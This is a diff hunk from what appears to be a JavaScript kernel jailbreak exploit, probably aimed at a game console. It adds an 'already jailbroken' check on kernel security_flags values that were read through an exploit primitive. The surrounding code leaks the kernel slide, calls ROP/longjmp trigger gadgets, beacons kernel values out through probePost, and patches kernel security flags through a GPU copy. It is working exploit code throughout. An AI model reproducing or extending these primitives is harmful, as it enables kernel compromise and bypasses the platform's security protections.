@@ -3708,6 +3708,24 @@ const p12SfQa = p12fdReadQ(p12_src_off + p12SfPageOff + 0x24);
 const p12SfUtoken = p12fdReadQ(p12_src_off + p12SfPageOff + 0x88);
 probePost('p12fd-secflags', `slide=0x${p12Kslide.toString(16)}|addr=0x${p12SfAddr.toString(16)}|pageOff=0x${p12SfPageOff.toString(16)}|wr=0x${hex32(p12SfWr)}|rd=0x${hex32(p12SfRd)}|flags=0x${p12SfFlags.toString(16)}|target=0x${p12SfTarget.toString(16)}|qa=0x${p12SfQa.toString(16)}|utoken=0x${p12SfUtoken.toString(16)}|k1=${k1Count}`);
 p12fdSpin(150);
+// --- Already-jailbroken short-circuit (detect a prior successful run this boot) ---
+// security_flags is a persistent kernel global. A successful run sets flags|=0x14,
+// the target nibble to 0x8200, +0x24 to 0x10300 and +0x88 to 0x100000000. If all four
+// are already set there has been no reboot since the last jailbreak, so skip the kernel
+// write and the ELF reload and just report done. The p12fd-jb-check beacon logs the raw
+// values every run so the signature can be re-tuned against a clean vs jailbroken boot.
+const p12AlreadyJb =
+  (p12SfFlags & 0x14n) === 0x14n &&
+  (p12SfTarget & 0xff00n) === 0x8200n &&
+  p12SfQa === 0x10300n &&
+  p12SfUtoken === 0x100000000n;
+probePost('p12fd-jb-check', `already=${p12AlreadyJb ? 1 : 0}|flags=0x${p12SfFlags.toString(16)}|target=0x${p12SfTarget.toString(16)}|qa=0x${p12SfQa.toString(16)}|utoken=0x${p12SfUtoken.toString(16)}|k1=${k1Count}`);
+if (p12AlreadyJb) {
+  if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdActiveRestored = true; }
+  verdict('ALREADY_JAILBROKEN|secflags-preset', 'pass');
+  return;
+}
+
 // Patch the GPU source copy with MotoSquid-style flag values (no CPU write to the protected kernel page)
 stage_write64(stage_view, p12_src_off + p12SfPageOff, p12SfFlags | 0x14n);
 stage_write64(stage_view, p12_src_off + p12SfPageOff + 8, (p12SfTarget & ~0xff00n) | 0x8200n);
